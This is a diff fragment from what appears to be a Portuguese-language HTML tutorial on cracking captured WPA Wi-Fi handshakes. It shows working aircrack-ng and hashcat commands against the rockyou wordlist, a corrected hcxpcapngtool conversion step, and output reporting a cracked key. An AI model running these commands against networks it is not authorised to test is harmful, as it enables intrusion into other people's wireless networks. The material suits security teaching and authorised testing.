@@ -131,7 +131,7 @@ aircrack-ng -w /usr/share/wordlists/rockyou.txt handshake-01.cap
 Tempo: 8m 12s  |  Velocidade: 28.921 chaves/s</span>
 
 <span class="cm"># Alternativa mais rápida: hashcat com GPU</span>
-hcxtools -i handshake-01.cap -o hash.hc22000
+hcxpcapngtool -o hash.hc22000 handshake-01.cap
 hashcat -m 22000 hash.hc22000 rockyou.txt
 <span class="cs">Session: Cracked - Velocidade: 2.1 MH/s (RTX 3080)</span></code></pre>
 </section>
